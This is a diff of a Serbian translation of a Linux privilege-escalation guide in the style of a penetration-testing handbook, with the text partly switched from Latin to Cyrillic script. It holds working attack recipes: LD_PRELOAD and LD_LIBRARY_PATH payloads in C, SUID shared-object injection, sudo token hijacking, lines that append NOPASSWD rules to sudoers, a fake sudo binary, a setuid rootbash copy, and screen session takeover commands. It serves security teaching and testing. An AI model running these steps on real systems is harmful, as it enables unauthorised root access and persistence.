 echo 'cp /bin/bash /var/tmp/rootbash; chmod 4755 /var/tmp/rootbash' >> /usr/local/bin/backup.sh
@@ -1522,24 +1522,24 @@ strings /path/to/suid_wrapper | grep -E '/bin/bash|\\.sh'
 ls -l /usr/local/bin/backup.sh
 ```
 
-Ovaj put napada je naročito čest u „maintenance“/„backup“ wrapperima koji se isporučuju u `/usr/local/bin`.
+Ovaj vektor napada naročito je čest kod omotnica za „održavanje“/„pravljenje rezervnih kopija“ koje se isporučuju u direktorijumu `/usr/local/bin`.
 
-### LD_PRELOAD & **LD_LIBRARY_PATH**
+### <span class="translation-source-anchor" id="ld_preload--ld_library_path"></span>LD_PRELOAD i **LD_LIBRARY_PATH**
 
-Promenljiva okruženja **LD_PRELOAD** koristi se za navođenje jedne ili više deljenih biblioteka (datoteka .so) koje loader treba da učita pre svih ostalih, uključujući standardnu C biblioteku (`libc.so`). Ovaj postupak je poznat kao preloading biblioteke.
+Promenljiva okruženja **LD_PRELOAD** koristi se za navođenje jedne ili više deljenih biblioteka (datoteka .so) koje će učitavač učitati pre svih ostalih, uključujući i standardnu C biblioteku (`libc.so`). Taj proces se naziva prethodno učitavanje biblioteke.
 
-Međutim, radi očuvanja bezbednosti sistema i sprečavanja zloupotrebe ove funkcije, naročito kod izvršnih datoteka **suid/sgid**, sistem primenjuje određene uslove:
+Međutim, radi očuvanja bezbednosti sistema i sprečavanja zloupotrebe ove funkcije, naročito kod **suid/sgid** izvršnih datoteka, sistem primenjuje određene uslove:
 
-- Loader zanemaruje **LD_PRELOAD** za izvršne datoteke kod kojih se stvarni ID korisnika (_ruid_) ne podudara sa efektivnim ID-jem korisnika (_euid_).
-- Kod izvršnih datoteka sa suid/sgid, preloaduju se samo biblioteke koje se nalaze u standardnim putanjama i koje takođe imaju suid/sgid.
+- Učitavač zanemaruje **LD_PRELOAD** za izvršne datoteke kod kojih se stvarni korisnički ID (_ruid_) ne podudara sa efektivnim korisničkim ID-om (_euid_).
+- Kod izvršnih datoteka sa suid/sgid bitom unapred se učitavaju samo biblioteke iz standardnih putanja koje takođe imaju suid/sgid bit.
 
-Do eskalacije privilegija može doći ako možete da izvršavate komande pomoću `sudo`, a izlaz komande `sudo -l` sadrži stavku **env_keep+=LD_PRELOAD**. Ova konfiguracija omogućava da se promenljiva okruženja **LD_PRELOAD** sačuva i prepozna čak i kada se komande izvršavaju pomoću `sudo`, što može dovesti do izvršavanja proizvoljnog koda sa povišenim privilegijama.<sup>[[9]](#references)</sup>
+До ескалације привилегија може доћи ако можете да извршавате команде помоћу `sudo`, а излаз команде `sudo -l` садржи ставку **env_keep+=LD_PRELOAD**. Ова конфигурација омогућава да се променљива окружења **LD_PRELOAD** задржи и препозна чак и када се команде извршавају помоћу `sudo`, што може довести до извршавања произвољног кода са повишеним привилегијама.<sup>[[9]](#references)</sup>
 
 ```
 Defaults        env_keep += LD_PRELOAD
 ```
 
-Sačuvaj kao **/tmp/pe.c**
+Сачувајте као **/tmp/pe.c**
 
 ```c
 #include <stdio.h>
@@ -1554,21 +1554,21 @@ void _init() {
 }
 ```
 
-Zatim ga **kompajlirajte** koristeći:
+Затим га **преведите** помоћу:
 
 ```bash
 cd /tmp
 gcc -fPIC -shared -o pe.so pe.c -nostartfiles
 ```
 
-Na kraju, **eskalirajte privilegije** pokretanjem
+На крају, **ескалирајте привилегије** покретањем
 
 ```bash
 sudo LD_PRELOAD=./pe.so <COMMAND> #Use any command you can run with sudo
 ```
 
 > [!CAUTION]
-> Sličan privesc može biti zloupotrebljen ako napadač kontroliše env promenljivu **LD_LIBRARY_PATH**, jer kontroliše putanju na kojoj će se tražiti biblioteke.
+> Сличан начин ескалације привилегија може да се злоупотреби ако нападач контролише променљиву окружења **LD_LIBRARY_PATH** , јер тиме контролише путању на којој ће се претраживати библиотеке.
 
 ```c
 #include <stdio.h>
@@ -1590,17 +1590,17 @@ gcc -o /tmp/libcrypt.so.1 -shared -fPIC /home/user/tools/sudo/library_path.c
 sudo LD_LIBRARY_PATH=/tmp <COMMAND>
 ```
 
-### SUID Binary – .so injection
+### <span class="translation-source-anchor" id="suid-binary--so-injection"></span>SUID бинарна датотека – убацивање .so библиотеке
 
-Kada naiđete na binarnu datoteku sa **SUID** dozvolama koja deluje neobično, dobra je praksa da proverite da li ispravno učitava **.so** datoteke. To možete proveriti pokretanjem sledeće komande:<sup>[[17]](#references)</sup>
+Када наиђете на бинарну датотеку са дозволама **SUID** која делује необично, добро је проверити да ли правилно учитава датотеке **.so** . То можете да проверите покретањем следеће команде:<sup>[[17]](#references)</sup>
 
 ```bash
 strace <SUID-BINARY> 2>&1 | grep -i -E "open|access|no such file"
 ```
 
-Na primer, nailazak na grešku poput _"open(“/path/to/.config/libcalc.so”, O_RDONLY) = -1 ENOENT (No such file or directory)"_ ukazuje na mogućnost exploit-a.
+На пример, појава грешке попут _"open(“/path/to/.config/libcalc.so”, O_RDONLY) = -1 ENOENT (Не постоји таква датотека или директоријум)"_ указује на могућност експлоатације.
 
-Da bi se ovo iskoristilo, potrebno je napraviti C datoteku, recimo _"/path/to/.config/libcalc.c"_, koja sadrži sledeći kod:
+Да бисте је експлоатисали, направите C датотеку, на пример _"/path/to/.config/libcalc.c"_, која садржи следећи код:
 
 ```c
 #include <stdio.h>
@@ -1613,17 +1613,17 @@ void inject(){
 }
 ```
 
-Ovaj kod, nakon što se kompajlira i izvrši, ima za cilj da podigne privilegije manipulisanjem dozvolama fajlova i pokretanjem shell-a sa povišenim privilegijama.
+Овај код, након превођења и извршавања, настоји да повиси привилегије изменом дозвола за датотеке и покретањем љуске са повишеним привилегијама.
 
-Kompajlirajte gornji C fajl u deljeni objekat (.so) pomoću:
+Преведите наведену C датотеку у датотеку дељеног објекта (.so) помоћу:
 
 ```bash
 gcc -shared -o /path/to/.config/libcalc.so -fPIC /path/to/.config/libcalc.c
 ```
 
-Konačno, pokretanje pogođene SUID binarne datoteke trebalo bi da aktivira exploit, što može dovesti do kompromitovanja sistema.
+На крају, покретање рањиве SUID бинарне датотеке требало би да активира експлоатацију и омогући потенцијално компромитовање система.
 
-## Shared Object Hijacking
+## <span class="translation-source-anchor" id="shared-object-hijacking"></span>Отимање дељеног објекта
 
 ```bash
 # Lets find a SUID using a non-standard library
@@ -1635,7 +1635,7 @@ readelf -d payroll  | grep PATH
 0x000000000000001d (RUNPATH)            Library runpath: [/development]
 ```
 
-Sada kada smo pronašli SUID binary koji učitava biblioteku iz fascikle u koju možemo da pišemo, hajde da napravimo biblioteku u toj fascikli sa potrebnim imenom:
+Сада када смо пронашли SUID бинарну датотеку која учитава библиотеку из фасцикле у коју можемо да уписујемо, направимо у тој фасцикли библиотеку са потребним именом:
 
 ```c
 //gcc src.c -fPIC -shared -o /development/libshared.so
@@ -1650,24 +1650,26 @@ void hijack() {
 }
 ```
 
-Ako dobijete grešku kao što je
+Ако добијете грешку као што је
 
 ```shell-session
 ./suid_bin: symbol lookup error: ./suid_bin: undefined symbol: a_function_name
 ```
 
-to znači da biblioteka koju ste generisali mora da ima funkciju pod nazivom `a_function_name`.
+то значи да библиотека коју сте направили мора да садржи функцију под називом `a_function_name`.
 
 ### GTFOBins
 
-[**GTFOBins**](https://gtfobins.github.io) je pažljivo sastavljena lista Unix binarnih datoteka koje napadač može da iskoristi za zaobilaženje lokalnih bezbednosnih ograničenja. [**GTFOArgs**](https://gtfoargs.github.io/) je isto to, ali za slučajeve u kojima možete da **ubacujete samo argumente** u komandu.
+[**GTFOBins**](https://gtfobins.github.io) је уређен списак Unix бинарних датотека које нападач може да искористи за заобилажење локалних безбедносних ограничења. [**GTFOArgs**](https://gtfoargs.github.io/) је исти такав списак за случајеве када можете да **убаците само аргументе** у команду.
 
-Projekat prikuplja legitimne funkcije Unix binarnih datoteka koje se mogu zloupotrebiti za izlazak iz ograničenih shell-ova, eskalaciju ili održavanje povišenih privilegija, prenos datoteka, pokretanje bind i reverse shell-ova i obavljanje drugih zadataka nakon eksploatacije.
+Пројекат прикупља легитимне функције Unix бинарних датотека које се могу злоупотребити за излазак из ограничених љуски, ескалацију или задржавање повишених привилегија, пренос датотека, покретање љуски са слушајућом и обрнутом везом и обављање других задатака након експлоатације.
 
-> gdb -nx -ex '!sh' -ex quit\
-> sudo mysql -e '! /bin/sh'\
-> strace -o /dev/null /bin/sh\
-> sudo awk 'BEGIN {system("/bin/sh")}'
+```bash
+gdb -nx -ex '!sh' -ex quit
+sudo mysql -e '! /bin/sh'
+strace -o /dev/null /bin/sh
+sudo awk 'BEGIN {system("/bin/sh")}'
+```
 
 
 {{#ref}}
@@ -1681,24 +1683,24 @@ https://gtfoargs.github.io/
 
 ### FallOfSudo
 
-Ako možete da pristupite komandi `sudo -l`, možete da upotrebite alat [**FallOfSudo**](https://github.com/CyberOne-Security/FallofSudo) da proverite da li može da pronađe način za eksploataciju nekog sudo pravila.
+Ако можете да приступите команди `sudo -l`, помоћу алатке [**FallOfSudo**](https://github.com/CyberOne-Security/FallofSudo) можете да проверите да ли она проналази начин за експлоатацију неког sudo правила.
 
-### Ponovno korišćenje Sudo tokena
+### <span class="translation-source-anchor" id="reusing-sudo-tokens"></span>Поновна употреба sudo токена
 
-U slučajevima kada imate **sudo pristup**, ali ne i lozinku, možete da eskalirate privilegije tako što ćete **sačekati izvršavanje sudo komande, a zatim preoteti token sesije**.<sup>[[18]](#references)</sup>
+Ако имате **приступ команди sudo** , али не и лозинку, можете да ескалирате привилегије тако што ћете **сачекати извршавање sudo команде, а затим отети токен сесије**.<sup>[[18]](#references)</sup>
 
-Uslovi za eskalaciju privilegija:
+Zahtevi za eskalaciju privilegija:
 
-- Već imate shell kao korisnik "_sampleuser_"
-- "_sampleuser_" je **koristio `sudo`** za izvršavanje nečega u **poslednjih 15 minuta** (to je podrazumevano trajanje sudo tokena, koji nam omogućava da koristimo `sudo` bez unošenja lozinke)
-- Vrednost komande `cat /proc/sys/kernel/yama/ptrace_scope` je 0
+- Već imate shell kao korisnik „_sampleuser_“
+- „_sampleuser_“ je **koristio `sudo`** za izvršavanje nečega u **poslednjih 15 minuta** (to je podrazumevano trajanje sudo tokena koji nam omogućava da koristimo `sudo` bez unošenja lozinke)
+- `cat /proc/sys/kernel/yama/ptrace_scope` ima vrednost 0
 - `gdb` je dostupan (možete da ga otpremite)
 
-(`ptrace_scope` možete privremeno da omogućite komandom `echo 0 | sudo tee /proc/sys/kernel/yama/ptrace_scope` ili trajno tako što ćete izmeniti `/etc/sysctl.d/10-ptrace.conf` i postaviti `kernel.yama.ptrace_scope = 0`)
+(Možete privremeno da omogućite `ptrace_scope` pomoću `echo 0 | sudo tee /proc/sys/kernel/yama/ptrace_scope` ili trajno izmenom `/etc/sysctl.d/10-ptrace.conf` i postavljanjem vrednosti `kernel.yama.ptrace_scope = 0`)
 
-Ako su ispunjeni svi ovi uslovi, **možete da eskalirate privilegije pomoću:** [**https://github.com/nongiach/sudo_inject**](https://github.com/nongiach/sudo_inject)
+Ako su ispunjeni svi ovi zahtevi, **možete da eskalirate privilegije pomoću:** [**https://github.com/nongiach/sudo_inject**](https://github.com/nongiach/sudo_inject)
 
-- **Prvi exploit** (`exploit.sh`) kreira binarnu datoteku `activate_sudo_token` u _/tmp_. Možete da je upotrebite za **aktiviranje sudo tokena u svojoj sesiji** (nećete automatski dobiti root shell; pokrenite `sudo su`):
+- **Prvi eksploat** (`exploit.sh`) će napraviti binarnu datoteku `activate_sudo_token` u direktorijumu _/tmp_. Možete da je upotrebite da **aktivirate sudo token u svojoj sesiji** (nećete automatski dobiti root shell; izvršite `sudo su`):
 
 ```bash
 bash exploit.sh
@@ -1706,24 +1708,24 @@ bash exploit.sh
 sudo su
 ```
 
-- **Drugi exploit** (`exploit_v2.sh`) će kreirati sh shell u _/tmp_ **u vlasništvu root-a sa setuid bitom**
+- **Drugi eksploat** (`exploit_v2.sh`) će napraviti sh shell u direktorijumu _/tmp_ , **u vlasništvu root korisnika i sa setuid bitom**
 
 ```bash
 bash exploit_v2.sh
 /tmp/sh -p
 ```
 
-- **Treći exploit** (`exploit_v3.sh`) će **kreirati sudoers fajl** koji čini **sudo tokene večnim i omogućava svim korisnicima da koriste sudo**
+- **Treći eksploat** (`exploit_v3.sh`) će **napraviti sudoers datoteku** koja čini **sudo tokene trajnim i omogućava svim korisnicima da koriste sudo**
 
 ```bash
 bash exploit_v3.sh
 sudo su
 ```
 
-### /var/run/sudo/ts/\<Username>
+### <span class="translation-source-anchor" id="varrunsudotsusername"></span>/var/run/sudo/ts/\<Korisničko ime>
 
-Ako imate **dozvole za upisivanje** u fasciklu ili u bilo koju od kreiranih datoteka unutar fascikle, možete koristiti binarni fajl [**write_sudo_token**](https://github.com/nongiach/sudo_inject/tree/master/extra_tools) da **kreirate sudo token za korisnika i PID**.\
-Na primer, ako možete da prepišete datoteku _/var/run/sudo/ts/sampleuser_ i imate shell kao taj korisnik sa PID-om 1234, možete **dobiti sudo privilegije** bez potrebe da znate lozinku tako što ćete uraditi:
+Ako imate **dozvolu za pisanje** u direktorijumu ili u neku od datoteka napravljenih u njemu, možete da upotrebite binarni fajl [**write_sudo_token**](https://github.com/nongiach/sudo_inject/tree/master/extra_tools) da biste **napravili sudo token za korisnika i PID**.\
+Na primer, ako možete da prepišete datoteku _/var/run/sudo/ts/sampleuser_ i imate shell kao taj korisnik sa PID-om 1234, možete da **dobijete sudo privilegije** bez poznavanja lozinke, ovako:
 
 ```bash
 ./write_sudo_token 1234 > /var/run/sudo/ts/sampleuser
@@ -1731,7 +1733,7 @@ Na primer, ako možete da prepišete datoteku _/var/run/sudo/ts/sampleuser_ i im
 
 ### /etc/sudoers, /etc/sudoers.d
 
-Datoteka `/etc/sudoers` i datoteke unutar direktorijuma `/etc/sudoers.d` određuju ko može da koristi `sudo` i kako. Ove datoteke **po podrazumevanim podešavanjima mogu da čitaju samo korisnik root i grupa root**.\
+Datoteka `/etc/sudoers` i datoteke u direktorijumu `/etc/sudoers.d` određuju ko može da koristi `sudo` i na koji način. Ove datoteke **podrazumevano mogu da čitaju samo korisnik root i grupa root**.\
 **Ako** možete da **čitate** ovu datoteku, možda ćete moći da **dođete do zanimljivih informacija**, a ako možete da **pišete** u bilo koju datoteku, moći ćete da **eskalirate privilegije**.
 
 ```bash
@@ -1739,14 +1741,14 @@ ls -l /etc/sudoers /etc/sudoers.d/
 ls -ld /etc/sudoers.d/
 ```
 
-Ako možete da upisujete, možete zloupotrebiti ovu dozvolu.
+Ako imate dozvolu za pisanje, možete da je zloupotrebite
 
 ```bash
 echo "$(whoami) ALL=(ALL) NOPASSWD: ALL" >> /etc/sudoers
 echo "$(whoami) ALL=(ALL) NOPASSWD: ALL" >> /etc/sudoers.d/README
 ```
 
-Još jedan način da se zloupotrebe ove dozvole:
+Još jedan način za zloupotrebu ovih dozvola:
 
 ```bash
 # makes it so every terminal can sudo
@@ -1757,7 +1759,7 @@ echo "Defaults timestamp_timeout=-1" >> /etc/sudoers.d/win
 
 ### DOAS
 
-Postoje alternative za binarnu datoteku `sudo`, kao što je `doas` za OpenBSD. Ne zaboravite da proverite konfiguraciju u `/etc/doas.conf`
+Postoje alternative binarnom fajlu `sudo`, poput `doas` za OpenBSD; ne zaboravite da proverite njegovu konfiguraciju u datoteci `/etc/doas.conf`
 
 ```bash
 permit nopass demo as root cmd vim
@@ -1765,22 +1767,22 @@ permit nopass demo as root cmd python3
 permit nopass keepenv demo as root cmd /opt/backup.sh
 ```
 
-Ako `doas` dozvoljava editor ili interpreter, proverite mogućnosti za escape u stilu GTFOBins:
+Ako `doas` dozvoljava upotrebu editora ili interpretera, proverite mogućnosti za zaobilaženje ograničenja u stilu GTFOBins:
 
 ```bash
 doas vim
 :!/bin/sh
 ```
 
-Pravilo za `doas` koje omogućava pokretanje kao root i koristi originalni `dstat` zasnovan na Pythonu takođe zaslužuje proveru putanja za pluginove. U [uputstvu](https://github.com/dstat-real/dstat/blob/master/docs/dstat.1) i [izvornom kodu](https://github.com/dstat-real/dstat/blob/master/dstat) navedeni su `/usr/share/dstat/` i `/usr/local/share/dstat/` među lokacijama za `dstat_*.py` pluginove. Ako trenutni korisnik može da upisuje u lokaciju koju instalirana verzija zaista koristi i da pretražuje tu lokaciju, izabrani plugin može da se pokrene sa `doas` RunAs identitetom. Proverite efektivno pravilo, pretragu pluginova u toj verziji, dozvole ili ACL-ove za direktorijum i njegove nadređene direktorijume, kao i da li pozivalac može da izabere plugin; samo `dstat` pravilo ili direktorijum u koji može da se upisuje predstavljaju tek trag. Druge implementacije `dstat`-a mogu da koriste drugačije sisteme za pluginove. Pasivno pregledajte metapodatke, bez učitavanja plugina.
+Pravilo `doas` koje omogućava root pristup originalnom alatu `dstat`, zasnovanom na Pythonu, takođe je vredno provere putanje do dodataka. У његовом [приручнику](https://github.com/dstat-real/dstat/blob/master/docs/dstat.1) и [изворном коду](https://github.com/dstat-real/dstat/blob/master/dstat) наводе се `/usr/share/dstat/` и `/usr/local/share/dstat/` као локације за додатке `dstat_*.py`. Ако тренутни корисник може да уписује у локацију коју инсталирана верзија заиста користи и да је претражује, изабрани додатак може да се покрене са идентитетом RunAs из `doas`. Проверите ефективно правило, начин претраживања додатака у тој верзији, дозволе или ACL-ове директоријума и родитељских директоријума, као и то да ли позивалац може да изабере додатак; само правило за `dstat` или директоријум у који може да се уписује представљају само назнаку. Друге имплементације `dstat` могу да користе другачије системе додатака. Пасивно прегледајте метаподатке, без учитавања додатка.
 
-### Sudo Hijacking
+### <span class="translation-source-anchor" id="sudo-hijacking"></span>Отмица команде sudo
 
-Ako znate da se **korisnik obično povezuje sa mašinom i koristi `sudo`** za eskalaciju privilegija, a dobili ste shell u kontekstu tog korisnika, možete **napraviti novu izvršnu datoteku `sudo`** koja će izvršiti vaš kod kao root, a zatim korisnikovu komandu. Potom **izmenite $PATH** korisničkog konteksta (na primer, dodavanjem nove putanje u .bash_profile) kako bi se pri korisnikovom pokretanju komande `sudo` izvršila vaša izvršna datoteka `sudo`.
+Ако знате да се **корисник обично повезује са машином и користи `sudo`** за повећање привилегија, а добили сте приступ љусци у контексту тог корисника, можете **да направите нову извршну датотеку sudo** која ће извршити ваш код као root, а затим и корисникову команду. Затим, **измените $PATH** контекста корисника (на пример, додавањем нове путање у .bash_profile) како би се при покретању команде sudo извршила ваша извршна датотека sudo.
 
-Imajte na umu da, ako korisnik koristi drugu školjku (ne bash), moraćete da izmenite druge datoteke kako biste dodali novu putanju. Na primer, [sudo-piggyback](https://github.com/APTy/sudo-piggyback) menja `~/.bashrc`, `~/.zshrc` i `~/.bash_profile`. Drugi primer možete pronaći u [bashdoor.py](https://github.com/n00py/pOSt-eX/blob/master/empire_modules/bashdoor.py)
+Имајте на уму да ћете, ако корисник користи другу љуску (не bash), морати да измените друге датотеке да бисте додали нову путању. На пример, [sudo-piggyback](https://github.com/APTy/sudo-piggyback) мења `~/.bashrc`, `~/.zshrc`, `~/.bash_profile`. Други пример можете пронаћи у [bashdoor.py](https://github.com/n00py/pOSt-eX/blob/master/empire_modules/bashdoor.py)
 
-Ili pokrenite nešto poput:
+Или покретањем нечег попут:
 
 ```bash
 cat >/tmp/sudo <<EOF
@@ -1797,16 +1799,16 @@ echo $PATH
 sudo ls
 ```
 
-## Deljena biblioteka
+## <span class="translation-source-anchor" id="shared-library"></span>Дељена библиотека
 
 ### ld.so
 
-Datoteka `/etc/ld.so.conf` pokazuje **odakle potiču učitane konfiguracione datoteke**. Obično ova datoteka sadrži sledeću putanju: `include /etc/ld.so.conf.d/*.conf`
+Датотека `/etc/ld.so.conf` показује **одакле потичу учитане конфигурационе датотеке**. Обично ова датотека садржи следећу путању: `include /etc/ld.so.conf.d/*.conf`
 
-To znači da će konfiguracione datoteke iz `/etc/ld.so.conf.d/*.conf` biti pročitane. Ove konfiguracione datoteke **upućuju na druge fascikle** u kojima će se **pretraživati** **biblioteke**. Na primer, sadržaj datoteke `/etc/ld.so.conf.d/libc.conf` je `/usr/local/lib`. **To znači da će sistem pretraživati biblioteke u fascikli `/usr/local/lib`**.
+То значи да ће се читати конфигурационе датотеке из `/etc/ld.so.conf.d/*.conf`. Ова конфигурациона датотека **упућује на друге фасцикле** у којима ће се **тражити** **библиотеке** . На пример, садржај датотеке `/etc/ld.so.conf.d/libc.conf` је `/usr/local/lib`. **То значи да ће систем тражити библиотеке унутар фасцикле `/usr/local/lib`**.
 
-Ako iz bilo kog razloga **korisnik ima dozvole za pisanje** u bilo koju od navedenih putanja: `/etc/ld.so.conf`, `/etc/ld.so.conf.d/`, bilo koju datoteku unutar `/etc/ld.so.conf.d/` ili bilo koju fasciklu navedenu u konfiguracionoj datoteci unutar `/etc/ld.so.conf.d/*.conf`, možda će moći da eskalira privilegije.\
-Pogledajte **kako da exploitujete ovu pogrešnu konfiguraciju** na sledećoj stranici:
+Ако из неког разлога **корисник има дозволе за уписивање** у било коју од наведених путања: `/etc/ld.so.conf`, `/etc/ld.so.conf.d/`, било коју датотеку унутар `/etc/ld.so.conf.d/` или било коју фасциклу наведену у конфигурационој датотеци унутар `/etc/ld.so.conf.d/*.conf`, можда ће моћи да повећа привилегије.\
+Погледајте **како да искористите ову погрешну конфигурацију** на следећој страници:
 
 
 {{#ref}}
@@ -1826,7 +1828,7 @@ level15@nebula:/home/flag15$ ldd ./flag15
  /lib/ld-linux.so.2 (0x005bb000)
 ```
 
-Kopiranjem biblioteke u `/var/tmp/flag15/`, program će je koristiti sa ove lokacije, kako je navedeno u promenljivoj `RPATH`.
+Копирањем библиотеке у `/var/tmp/flag15/`, програм ће је користити на тој локацији, како је наведено у променљивој `RPATH`.
 
 ```
 level15@nebula:/home/flag15$ cp /lib/i386-linux-gnu/libc.so.6 /var/tmp/flag15/
@@ -1837,7 +1839,7 @@ level15@nebula:/home/flag15$ ldd ./flag15
  /lib/ld-linux.so.2 (0x00737000)
 ```
 
-Zatim napravite zlonamernu biblioteku u `/var/tmp` pomoću `gcc -fPIC -shared -static-libgcc -Wl,--version-script=version,-Bstatic exploit.c -o libc.so.6`
+Затим направите злонамерну библиотеку у `/var/tmp` помоћу `gcc -fPIC -shared -static-libgcc -Wl,--version-script=version,-Bstatic exploit.c -o libc.so.6`
 
 ```c
 #include<stdlib.h>
@@ -1852,26 +1854,26 @@ int __libc_start_main(int (*main) (int, char **, char **), int argc, char ** ubp
 }
 ```
 
-## Mogućnosti
+## <span class="translation-source-anchor" id="capabilities"></span>Могућности
 
-Linux capabilities obezbeđuju **procesu podskup dostupnih root privilegija**. Time se root **privilegije dele na manje, zasebne jedinice**. Svaka od ovih jedinica zatim može nezavisno da se dodeli procesima. Na ovaj način se smanjuje ukupan skup privilegija, čime se umanjuje rizik od eksploatacije.\
-Pročitajte sledeću stranicu da biste **saznali više o capabilities i načinima njihove zloupotrebe**:
+Могућности система Linux процесу обезбеђују **подскуп доступних root привилегија**. Ово ефективно дели root **привилегије на мање и засебне јединице**. Свака од ових јединица затим се може независно доделити процесима. На овај начин се смањује укупан скуп привилегија, чиме се умањује ризик од експлоатације.\
+Прочитајте следећу страницу да бисте **сазнали више о могућностима и начинима њихове злоупотребе**:
 
 
 {{#ref}}
 ../../interesting-files-permissions/linux-capabilities.md
 {{#endref}}
 
-## Dozvole direktorijuma
+## <span class="translation-source-anchor" id="directory-permissions"></span>Дозволе директоријума
 
-U direktorijumu, **bit za „execute“** znači da korisnik na koga se odnosi može da uđe u fasciklu pomoću komande „**cd**“.\
-Bit za **„read“** znači da korisnik može da **izlista** **datoteke**, a bit za **„write“** znači da može da **briše** i **kreira** nove **datoteke**.
+У директоријуму, **бит за „извршавање“** значи да погођени корисник може да уђе у фасциклу помоћу команде „**cd**“.\
+Бит **„читање“** значи да корисник може да **излиста** **датотеке**, а бит **„писање“** значи да корисник може да **брише** и **креира** нове **датотеке**.
 
-## ACLs
+## <span class="translation-source-anchor" id="acls"></span>ACL-ови
 
-Access Control Lists (ACLs) predstavljaju sekundarni sloj diskrecionih dozvola, koji može da **nadjača tradicionalne ugo/rwx dozvole**. Ove dozvole unapređuju kontrolu pristupa datotekama ili direktorijumima tako što omogućavaju ili uskraćuju prava određenim korisnicima koji nisu vlasnici niti pripadaju grupi. Ovaj nivo **preciznosti omogućava detaljnije upravljanje pristupom**. Više detalja možete pronaći [**ovde**](https://linuxconfig.org/how-to-manage-acls-on-linux).<sup>[[19]](#references)</sup>
+Листе контроле приступа (ACL-ови) представљају додатни слој дискреционих дозвола који може да **надјача традиционалне дозволе ugo/rwx**. Ове дозволе побољшавају контролу приступа датотекама и директоријумима тако што омогућавају или ускраћују права одређеним корисницима који нису власници нити су чланови групе. Овај ниво **детаљности омогућава прецизније управљање приступом**. Више детаља можете пронаћи [**овде**](https://linuxconfig.org/how-to-manage-acls-on-linux).<sup>[[19]](#references)</sup>
 
-**Dodelite** korisniku „kali“ dozvole za čitanje i pisanje nad datotekom:
+**Доделите** кориснику „kali“ дозволе за читање и писање над датотеком:
 
 ```bash
 setfacl -m u:kali:rw file.txt
@@ -1880,22 +1882,22 @@ setfacl -m u:kali:rw file.txt
 setfacl -b file.txt #Remove the ACL of the file
 ```
 
-**Pribavite** fajlove sa određenim ACL-ovima iz sistema:
+**Пронађите** на систему датотеке са одређеним ACL-овима:
 
 ```bash
 getfacl -t -s -R -p /bin /etc /home /opt /root /sbin /usr /tmp 2>/dev/null
 ```
 
-### Skriveni ACL backdoor u sudoers drop-in datotekama
+### <span class="translation-source-anchor" id="hidden-acl-backdoor-on-sudoers-drop-ins"></span>Скривена ACL задња врата у датотекама sudoers.d
 
-Česta pogrešna konfiguracija je datoteka u `/etc/sudoers.d/` u vlasništvu root-a, sa režimom `440`, koja ipak putem ACL-a omogućava korisniku sa niskim privilegijama pristup za pisanje.
+Честа погрешна конфигурација је датотека у `/etc/sudoers.d/` у власништву корисника root, са режимом `440`, која ипак даје приступ писању непривилегованом кориснику путем ACL-а.
 
 ```bash
 ls -l /etc/sudoers.d/*
 getfacl /etc/sudoers.d/<file>
 ```
 
-Ako vidite nešto poput `user:alice:rw-`, korisnik može dodati sudo pravilo uprkos restriktivnim bitovima režima:
+Ако видите нешто попут `user:alice:rw-`, корисник може да дода sudo правило упркос рестриктивним битовима режима:
 
 ```bash
 echo 'alice ALL=(ALL) NOPASSWD:ALL' >> /etc/sudoers.d/<file>
@@ -1903,15 +1905,15 @@ visudo -cf /etc/sudoers.d/<file>
 sudo -l
 ```
 
-Ovo je putanja za ACL persistence/privesc visokog uticaja, jer se lako previdi pri pregledima koji se oslanjaju samo na `ls -l`.
+Ово је ACL пут за постојаност/повишење привилегија са великим утицајем, јер га је лако превидети приликом прегледа који се ослања само на `ls -l`.
 
-## Otvorene shell sesije
+## <span class="translation-source-anchor" id="open-shell-sessions"></span>Отворене љуске
 
-Pristup GNU Screen sesijama između korisnika zavisi od konfiguracije i ACL-a aktivne sesije, a ne samo od njene verzije. [GNU Screen documents](https://www.gnu.org/software/screen/manual/html_node/Multiuser-Session.html) da mora biti kompajliran sa podrškom za više korisnika; `multiuser on` i dozvola `acladd` ili odgovarajuća dozvola `aclchg` omogućavaju drugom korisniku da se poveže. [The manual also requires setuid-root](https://www.gnu.org/software/screen/manual/html_node/Invoking-Screen.html) za pronalaženje sesije između korisnika. Samo vidljiva soket datoteka u vlasništvu root-a ili SUID `screen` binarna datoteka ne dokazuju da je root shell dostupan za povezivanje. Pre nego što to smatrate eskalacijom privilegija, proverite da li aktivna sesija podržava više korisnika, da li trenutni korisnik ima efektivne dozvole za unos komandi i da li se shell u toj sesiji izvršava kao privilegovani vlasnik.
+Приступ GNU Screen сесији другог корисника зависи од **конфигурације и ACL-а покренуте сесије**, а не само од њене верзије. [Документација GNU Screen-а](https://www.gnu.org/software/screen/manual/html_node/Multiuser-Session.html) наводи да програм мора бити изграђен са подршком за више корисника; `multiuser on` и дозвола `acladd` или одговарајућа дозвола `aclchg` омогућавају другом кориснику да се прикључи. [Приручник такође захтева setuid-root](https://www.gnu.org/software/screen/manual/html_node/Invoking-Screen.html) за проналажење сесије другог корисника. Само видљива сокет-датотека у власништву корисника root или бинарна датотека `screen` са SUID битом не доказују да је могуће прикључити се на љуску са root привилегијама. Пре него што то сматрате начином за ескалацију привилегија, потврдите да је активна сесија вишекорисничка, да тренутни корисник има ефективну дозволу за унос команди и њихово извршавање и да се љуска у тој сесији покреће као привилеговани власник.
 
-### Hijacking screen sesija
+### <span class="translation-source-anchor" id="screen-sessions-hijacking"></span>отимање сесија screen-а
 
-**Izlistaj screen sesije**
+**Прикажи screen сесије**
 
 ```bash
 screen -ls
@@ -1921,9 +1923,9 @@ screen -ls <username>/ # Show another user' screen sessions
 ls /run/screen/ /var/run/screen/ 2>/dev/null
 ```
 
-![otmica screen sesija - Lokacije socket-a (neki sistemi jednu lokaciju prikazuju kao simboličku vezu ka drugoj): ls /run/screen/ /var/run/screen/ 2 /dev/null](<../../images/image (141).png>)
+![Отимање screen сесија — локације сокета (неки системи једну приказују као симболичку везу ка другој): ls /run/screen/ /var/run/screen/ 2 /dev/null](<../../images/image (141).png>)
 
-**Povežite se sa sesijom**
+**Прикачи се на сесију**
 
 ```bash
 screen -dr <session> #The -d is to detach whoever is attached to it
@@ -1931,11 +1933,11 @@ screen -dr 3350.foo #In the example of the image
 screen -x [user]/[session id]
 ```
 
-## Otmica tmux sesija
+## <span class="translation-source-anchor" id="tmux-sessions-hijacking"></span>отимање tmux сесија
 
-Ovo je bio problem sa **starim verzijama tmux-a**. Nisam uspeo da preuzmem tmux sesiju (v2.1) koju je pokrenuo root, kao neprivilegovani korisnik.
+Ово је био проблем са **старијим верзијама tmux-а**. Нисам успео да отмем tmux сесију (v2.1) коју је покренуо root, као непривилеговани корисник.
 
-**Prikaži tmux sesije**
